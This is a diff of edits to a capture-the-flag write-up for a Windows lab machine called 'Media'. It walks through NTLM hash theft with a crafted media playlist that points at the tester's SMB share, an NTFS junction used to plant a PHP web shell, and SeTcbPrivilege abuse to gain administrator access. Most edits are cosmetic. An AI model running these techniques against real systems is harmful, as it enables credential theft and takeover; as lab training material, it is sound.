@@ -14,9 +14,9 @@ status: Complete
 
 ## 📋 Initial Info
 
-**Media** is a medium-difficulty Windows machine centered around an Apache XAMPP environment hosting a custom PHP application. The attack path begins with a file upload feature that accepts Windows Media Player-compatible files. By crafting a malicious media file, it's possible to trigger outbound authentication and capture the NTLMv2 hash of the user who opens it. After cracking the hash, the recovered credentials can be used to gain initial access to the target via SSH.
+**Media** is a medium difficulty Windows machine centered around an Apache XAMPP environment hosting a custom PHP application. The attack path begins with a file upload feature that accepts Windows Media Player-compatible files. By crafting a malicious media file, it's possible to trigger outbound authentication and capture the NTLMv2 hash of the user who opens it. After cracking the hash, the recovered credentials can be used to gain initial access to the target via SSH.
 
-Once on the box, reviewing the application's source code reveals how uploaded files are stored on disk. Understanding this process opens the door to an NTFS Junction attack, allowing a malicious PHP web shell to be written to a web-accessible location and ultimately leading to remote code execution.
+Once on the box, reviewing the application's source code reveals how uploaded files are stored on disk. Understanding this process opens the door to an NTFS Junction attack, allowing a malicious PHP web shell to be written to a web accessible location and ultimately leading to remote code execution.
 
 With code execution achieved under the web server's service account, the focus shifts to privilege escalation. The machine's intended path involves abusing the **SeTcbPrivilege** ("Act as part of the operating system"), a powerful Windows privilege that enables a process to impersonate arbitrary users and effectively grants a path to administrative access. Alternative escalation routes are also available by recovering the **SeImpersonatePrivilege**, which can then be leveraged to elevate directly to **NT AUTHORITY\SYSTEM**.
 
@@ -125,9 +125,9 @@ Nothing too promising here. I next notice an `UPLOAD FILE` section. I'm going to
 ![Upload](/images/media/Upload.png)
 
 
-One thing that immediately stood out was the file upload functionality. The application specifically mentions support for **Windows Media Player-compatible files**, which is interesting because several legacy Windows media playlist formats can reference remote resources.
+Immediately the file upload functionality stands out. The application specifically mentions support for **Windows Media Player compatible files**, which is interesting because several legacy Windows media playlist formats can reference remote resources.
 
-That got me thinking about NTLM authentication abuse. Windows will often attempt to authenticate automatically when accessing a remote SMB share, which can result in a user's NTLM hash being sent to an attacker-controlled system.
+That got me thinking about NTLM authentication abuse. Windows will often attempt to authenticate automatically when accessing a remote SMB share, which can result in a user's NTLM hash being sent to an attacker controlled system.
 
 A good overview of some of the risks associated with NTLM can be found here:
 
@@ -162,7 +162,7 @@ docs  jazz  LICENSE  NTLM  ntlm_theft.py  README.md  templates
 jazz.wax
 ```
 
-Looking at the contents of the generated file shows that it contains references back to my attacker-controlled host:
+Looking at the contents of the generated file shows that it contains references back to my attacker controlled host:
 
 ```shell
 ┌─[split@parrot:~/Tools/ntlm_theft/jazz]
@@ -172,7 +172,7 @@ https://10.10.14.239/test
 file://\\10.10.14.239/steal/file%
 ```
 
-The important line is the UNC path pointing to my machine. When a Windows host attempts to access that share, it will typically initiate NTLM authentication, sending a challenge-response hash that can be captured.
+The important line is the UNC path pointing to my machine. When a Windows host attempts to access that share, it will typically initiate NTLM authentication, sending a challenge/response hash that can be captured.
 
 Before uploading the file, I started Responder to listen for incoming authentication attempts:
 ```shell
@@ -197,7 +197,7 @@ When the file was accessed, the target reached out to my SMB listener and attemp
 
 ### NTLM Vulnerabilities Summary
 
-NTLM is a legacy Windows authentication protocol that is still widely used in many environments. A common issue is that Windows systems will automatically attempt authentication when accessing remote SMB shares or other network resources. Attackers can abuse this behavior by embedding references to attacker-controlled resources in files, emails, web pages, or documents. When a victim system accesses the resource, it may leak an NTLM challenge-response hash that can then be relayed to another service or cracked offline if the password is weak. Despite Microsoft's push toward Kerberos and modern authentication mechanisms, NTLM remains a frequent source of credential exposure and lateral movement opportunities during penetration tests.
+NTLM is a legacy Windows authentication protocol that is still widely used in many environments. A common issue is that Windows systems will automatically attempt authentication when accessing remote SMB shares or other network resources. Attackers can abuse this behavior by embedding references to attacker controlled resources in files, emails, web pages, or documents. When a victim system accesses the resource, it may leak an NTLM challenge/response hash that can then be relayed to another service or cracked offline if the password is weak. Despite Microsoft's push toward Kerberos and modern authentication mechanisms, NTLM remains a frequent source of credential exposure and lateral movement opportunities during penetration tests.
 
 #### HashCat
 
@@ -716,7 +716,7 @@ Apache executes shell
 Gain access as LOCAL SERVICE
 ```
 
-What initially appeared to be a simple media upload feature ultimately exposed two separate vulnerabilities: an NTLM hash disclosure issue through Windows Media Player and a junction-based file write primitive that allowed arbitrary files to be placed inside the web root. Chaining those issues together resulted in code execution and the next stage of compromise on the Media machine.
+What initially appeared to be a simple media upload feature ultimately exposed two separate vulnerabilities: an NTLM hash disclosure issue through Windows Media Player and a junction based file write primitive that allowed arbitrary files to be placed inside the web root. Chaining those issues together resulted in code execution and the next stage of compromise on the Media machine.
 
 ### Privilege Escalation to Administrator
 
@@ -794,7 +794,7 @@ SeTimeZonePrivilege           Change the time zone                Enabled
 
 Dropping into a shell from Meterpreter confirmed that the privilege was now enabled.
 
-A privilege like `SeTcbPrivilege` isn't something you exploit manually with built-in Windows commands. Instead, there are publicly available proof-of-concept tools designed specifically to abuse it.
+A privilege like `SeTcbPrivilege` isn't something you exploit manually with built-in Windows commands. Instead, there are publicly available proof of concept tools designed specifically to abuse it.
 
 I uploaded [tcb.exe](https://github.com/b4lisong/SeTcbPrivilege-Abuse/blob/main/TcbElevation-x64.exe), a utility that leverages `SeTcbPrivilege` to execute commands in a highly privileged security context.
 
@@ -872,6 +872,6 @@ The command completed successfully.
 
 Once connected, I checked the account information. At this point, `enox` has full administrative privileges on the machine.
 
-This was one of those privilege escalations where the hard part wasn't exploitation—it was recognizing that the privilege existed in the first place. Once I spotted `SeTcbPrivilege`, the path to Administrator was surprisingly short. Windows basically handed me the keys to the kingdom and politely asked if I'd like a guided tour.
+This was one of those privilege escalations where the hard part wasn't exploitation it was recognizing that the privilege existed in the first place. Once I spotted `SeTcbPrivilege`, the path to Administrator was surprisingly short.
 
-Can now collect the root.txt flag.
+I can now collect the root.txt flag.
